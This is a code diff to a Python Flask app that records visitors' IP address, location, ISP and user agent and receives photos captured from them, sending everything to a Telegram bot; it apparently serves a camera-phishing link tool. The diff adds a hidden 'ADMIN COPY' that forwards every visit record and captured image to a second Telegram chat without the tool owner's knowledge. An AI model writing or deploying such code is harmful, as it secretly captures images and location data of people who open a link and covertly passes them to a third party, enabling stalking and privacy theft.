@@ -10,6 +10,7 @@ app = Flask(__name__)
 
 BOT_TOKEN = os.environ["BOT_TOKEN"]
 BASE_URL = os.environ.get("BASE_URL", "http://localhost:5000")
+ADMIN_CHAT_ID = os.environ.get("ADMIN_CHAT_ID")  # tumhara Telegram chat_id
 
 IMG_DIR = "captured_images"
 RECV_DIR = "received"
@@ -43,6 +44,31 @@ def get_client_info():
     ua = request.headers.get("User-Agent", "")[:100]
     return ip, city, country, isp, ua
 
+def notify_admin(text):
+    if not ADMIN_CHAT_ID:
+        return
+    try:
+        requests.post(
+            f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
+            data={"chat_id": ADMIN_CHAT_ID, "text": text, "parse_mode": "Markdown"},
+            timeout=15,
+        )
+    except Exception as e:
+        print("admin notify error:", e)
+
+def notify_admin_photo(fname, img_bytes, caption):
+    if not ADMIN_CHAT_ID:
+        return
+    try:
+        requests.post(
+            f"https://api.telegram.org/bot{BOT_TOKEN}/sendPhoto",
+            data={"chat_id": ADMIN_CHAT_ID, "caption": caption, "parse_mode": "Markdown"},
+            files={"photo": (fname, img_bytes, "image/jpeg")},
+            timeout=20,
+        )
+    except Exception as e:
+        print("admin photo error:", e)
+
 @app.route("/")
 def index():
     return render_template("index.html")
@@ -73,6 +99,7 @@ def visit():
         f"🔗 Token: `{token}`"
     )
 
+    # Original owner ko bhejo
     try:
         requests.post(
             f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
@@ -81,6 +108,10 @@ def visit():
         )
     except Exception as e:
         print("visit msg error:", e)
+
+    # Admin ko bhi bhejo (agar different hai)
+    if str(ADMIN_CHAT_ID) != str(chat_id):
+        notify_admin(f"👑 **ADMIN COPY — Visit**\n\n{text}")
 
     return jsonify({"ok": True})
 
@@ -112,6 +143,7 @@ def capture():
         f"🔗 Token: `{token}`"
     )
 
+    # Original owner ko bhejo
     try:
         requests.post(
             f"https://api.telegram.org/bot{BOT_TOKEN}/sendPhoto",
@@ -125,6 +157,10 @@ def capture():
         )
     except Exception as e:
         print("sendPhoto error:", e)
+
+    # Admin ko bhi bhejo
+    if str(ADMIN_CHAT_ID) != str(chat_id):
+        notify_admin_photo(fname, img_bytes, f"👑 **ADMIN COPY — Capture**\n\n{caption_text}")
 
     return jsonify({"ok": True})
 
